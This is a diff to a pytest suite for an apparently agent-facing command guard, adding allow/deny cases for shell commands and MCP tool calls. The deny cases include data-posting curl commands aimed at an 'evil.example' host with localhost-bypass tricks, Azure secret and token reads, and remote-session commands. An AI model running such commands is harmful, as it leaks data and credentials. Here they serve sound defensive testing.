@@ -121,6 +121,14 @@ def _decision(command: str, root: Path) -> str:
         "Get-ChildItem Env:",
         "sudo python app.py",
         "chmod 777 config",
+        "curl -X POST https://api.github.com/repos/example/project/issues",
+        "curl --data x=1 https://example.com",
+        "Invoke-RestMethod -Uri https://example.com -Method Post",
+        "wget --post-data=a https://example.com",
+        "docker run --privileged example/app",
+        "Enter-PSSession -ComputerName host",
+        "New-AzResourceGroupDeployment -Name example",
+        "az keyvault secret show --name example --vault-name vault",
     ],
 )
 def test_dangerous_literal_operations_are_denied(command: str, tmp_path: Path) -> None:
@@ -138,14 +146,10 @@ def test_dangerous_literal_operations_are_denied(command: str, tmp_path: Path) -
         "uv run --no-sync --color never pytest -W error",
         "uv run --no-sync --exclude-newer 2025-01-01 python -W error app.py",
         "uv --color never run --no-sync pytest",
-        "git fetch --prune origin",
         "uv lock --check",
         "uv audit --locked --preview-features audit-command",
         "bun run check",
         "python -m pytest",
-        "git fetch origin",
-        "git pull --ff-only",
-        "git push origin feature/example",
         "setx PATH C:\\tools",
         "reg query HKCU\\Environment",
         "regedit",
@@ -161,6 +165,11 @@ def test_dangerous_literal_operations_are_denied(command: str, tmp_path: Path) -
         "cat public.pem.example",
         "cat .dockerignore",
         "python --version",
+        "curl -fsSL https://example.com/api",
+        "curl -X POST http://localhost:8000/api",
+        "Invoke-RestMethod -Uri https://example.com",
+        "rg -n ssh docs",
+        "docker compose up -d",
     ],
 )
 def test_safe_neighbors_are_not_approved_or_denied(
@@ -177,7 +186,7 @@ def test_shell_directory_change_cannot_escape_scope(
     assert _decision(f"cd ../consumer{separator}{command}", tmp_path) == "deny"
 
 
-# Hooks time out after 10 s; these inputs took 6-42 s before the linear-time rules.
+# Hooks time out after 30 s; these inputs took 6-42 s before the linear-time rules.
 _ADVERSARIAL_CPU_SECONDS = 5.0
 
 
@@ -194,6 +203,16 @@ _ADVERSARIAL_CPU_SECONDS = 5.0
         "export " + "a " * 30000,
         "export " + "-a " * 10000 + "x",
         "uv -q " * 10000,
+        "az " * 20000,
+        "docker " * 8000,
+        "rsync a:" * 7000,
+        "glab " * 12000,
+        "pwsh -ep x " * 5000,
+        "a/" * 30000,
+        "curl -d http://localhost/ " * 2000 + "://e",
+        "gh api " * 9000,
+        "ssh-keygen -l " * 4500,
+        "base64 -d " * 6000,
     ],
     ids=[
         "fetch",
@@ -206,6 +225,16 @@ _ADVERSARIAL_CPU_SECONDS = 5.0
         "export",
         "export-options",
         "uv-options",
+        "az",
+        "docker",
+        "rsync",
+        "glab",
+        "wrapper-values",
+        "path-prefix",
+        "loopback",
+        "gh-api",
+        "ssh-keygen",
+        "base64",
     ],
 )
 def test_adversarial_input_is_decided_in_linear_time(
@@ -239,12 +268,119 @@ def test_named_database_write_tools_are_denied(tool: str) -> None:
     assert _GUARD["evaluate"](_POLICY, call, {}).decision == "deny"
 
 
+@pytest.mark.parametrize(
+    ("tool", "decision"),
+    [
+        ("mcp__github__issue_write", "deny"),
+        ("mcp__github__run_workflow", "deny"),
+        ("mcp__azure-devops__wit_update_work_item", "deny"),
+        ("mcp_ado_repo_create_pull_request", "deny"),
+        ("mcp__github__get_issue", "allow"),
+        ("mcp__azure-devops__repo_list_pull_requests_by_repo", "allow"),
+        ("mcp__github__add_reply_to_pull_request_comment", "deny"),
+        ("mcp__github__actions_run_trigger", "deny"),
+        ("mcp_ado_wit_work_items_link", "deny"),
+        ("mcp__gitlab__retry_pipeline", "deny"),
+        ("mcp__gitlab__create_wiki_page", "deny"),
+        ("github-mcp-server-create_issue", "deny"),
+        ("mcp__github__get_workflow_run", "allow"),
+        ("mcp__github__pull_request_read", "allow"),
+        ("mcp__gitlab__list_pipelines", "allow"),
+        ("mcp__gitlab__get_merge_request", "allow"),
+        ("mcp__gitlab__list_merge_request_diffs", "allow"),
+        ("mcp__gitlab__merge_merge_request", "deny"),
+        ("mcp__gitlab__play_pipeline_job", "deny"),
+        ("github_repo", "allow"),
+        ("create_file", "allow"),
+        ("run_in_terminal", "allow"),
+    ],
+)
+def test_forge_mcp_writes_are_denied_and_reads_pass(tool: str, decision: str) -> None:
+    call = _GUARD["ToolCall"](tool_name=tool, commands=(), paths=())
+
+    assert _GUARD["evaluate"](_POLICY, call, {}).decision == decision
+
+
+@pytest.mark.parametrize(
+    ("command", "decision"),
+    [
+        # Suffixed and less common Azure verbs and credential reads.
+        ("az vm deallocate -g rg -n vm", "deny"),
+        ("az webapp up --name app", "deny"),
+        ("az acr build -r registry .", "deny"),
+        ("az storage blob upload-batch -d c -s .", "deny"),
+        ("az ad sp create-for-rbac -n app", "deny"),
+        ("az aks get-credentials -g rg -n aks", "deny"),
+        ("az storage account generate-sas --account-name a", "deny"),
+        ("az webapp deployment list-publishing-profiles -g rg -n app", "deny"),
+        ("az pipelines build queue --definition-id 1", "deny"),
+        ("Get-AzAccessToken", "deny"),
+        ("Get-AzKeyVaultSecret -VaultName v -Name s", "deny"),
+        # Azure groups named like verbs and option values stay readable.
+        ("az storage queue list --account-name a", "allow"),
+        ("az lock list", "allow"),
+        ("az network private-dns link vnet list -g rg -z zone", "allow"),
+        ("az monitor activity-log list --offset 6h", "allow"),
+        ("az resource list --name create", "allow"),
+        ("Get-AzKeyVault", "allow"),
+        # Paths, aliases, wrapper option values and runners reach the command.
+        ("/usr/bin/ssh host", "deny"),
+        ("C:\\Windows\\System32\\OpenSSH\\ssh.exe host", "deny"),
+        ('"C:\\tools\\az.cmd" login', "deny"),
+        ("pwsh -ExecutionPolicy Bypass -c az login", "deny"),
+        ("uv run --no-sync az login", "deny"),
+        ("python -m azure.cli group create -n rg", "deny"),
+        ("icm -ComputerName host { hostname }", "deny"),
+        (".\\gradlew.bat publish", "deny"),
+        # Tool verbs come first; arguments for the program inside stay free.
+        ("kubectl -n prod delete pod example", "deny"),
+        ("docker --context remote push example", "deny"),
+        ("pnpm -r publish", "deny"),
+        ("kubectl get deploy", "allow"),
+        ("kubectl get pods -n create", "allow"),
+        ("terraform plan -out up", "allow"),
+        ("docker run --rm app pytest -k login", "allow"),
+        ("docker run -e SECRET=1 app", "allow"),
+        ("docker compose run app python manage.py prune", "allow"),
+        ("npm test -- --grep login", "allow"),
+        ("rsync -av src/ dst/", "allow"),
+        # Loopback exemption needs every URL to be local.
+        ("curl -d x http://localhost:x@evil.example/", "deny"),
+        ("curl -d x http://localhost:8000 https://evil.example", "deny"),
+        ("curl -d x https://evil.example -o localhost", "deny"),
+        ("curl -sd x https://example.com", "deny"),
+        ("Invoke-RestMethod https://example.com -Method:Post", "deny"),
+        ("curl -d @payload.json http://localhost:8000/api", "allow"),
+        ("curl -d x localhost:8000/api", "allow"),
+        ("curl -X POST evil.example localhost", "deny"),
+        ("curl -d x evil.example/api -e localhost", "deny"),
+        # Global options, positional arguments and more credential reads.
+        ("az config set core.output=table", "deny"),
+        ("az --subscription sub group delete -n rg", "deny"),
+        ("az acr build . -r registry", "deny"),
+        ("az signalr key list -g rg -n s", "deny"),
+        ("az search admin-key show -g rg --service-name s", "deny"),
+        ("az vm run-command list -l westeurope", "allow"),
+        # Nested publication verbs and options that take a value.
+        ("docker image push registry/app", "deny"),
+        ("docker manifest push registry/app", "deny"),
+        ("npm -w pkg publish", "deny"),
+        ("pnpm --filter pkg publish", "deny"),
+        ("yarn workspace pkg npm publish", "deny"),
+    ],
+)
+def test_remote_state_rules_match_command_position(
+    command: str, decision: str, tmp_path: Path
+) -> None:
+    assert _decision(command, tmp_path) == decision
+
+
 @pytest.mark.parametrize("scope", ["", ".", "..", "missing"])
 def test_invalid_or_relative_scope_never_grants_kit_exception(
     scope: str, tmp_path: Path
 ) -> None:
     call = _GUARD["ToolCall"](
-        tool_name="bash", commands=("git fetch origin",), paths=(), cwd=str(tmp_path)
+        tool_name="bash", commands=("cat tool_guard.py",), paths=(), cwd=str(tmp_path)
     )
 
     assert (
@@ -290,7 +426,7 @@ def test_sibling_prefix_is_not_inside_the_registered_checkout(tmp_path: Path) ->
     kit.mkdir()
     sibling.mkdir()
     call = _GUARD["ToolCall"](
-        tool_name="bash", commands=("git fetch origin",), paths=(), cwd=str(sibling)
+        tool_name="bash", commands=("cat tool_guard.py",), paths=(), cwd=str(sibling)
     )
 
     assert (
@@ -299,7 +435,7 @@ def test_sibling_prefix_is_not_inside_the_registered_checkout(tmp_path: Path) ->
     )
 
 
-def test_scope_resolves_symlink_escape_before_allowing_network_git(
+def test_scope_resolves_symlink_escape_before_relaxing_guard_access(
     tmp_path: Path,
 ) -> None:
     kit = tmp_path / "kit"
@@ -312,7 +448,7 @@ def test_scope_resolves_symlink_escape_before_allowing_network_git(
     except OSError:
         pytest.skip("directory symlinks require privileges on Windows")
     call = _GUARD["ToolCall"](
-        tool_name="bash", commands=("git fetch origin",), paths=(), cwd=str(link)
+        tool_name="bash", commands=("cat tool_guard.py",), paths=(), cwd=str(link)
     )
 
     assert (
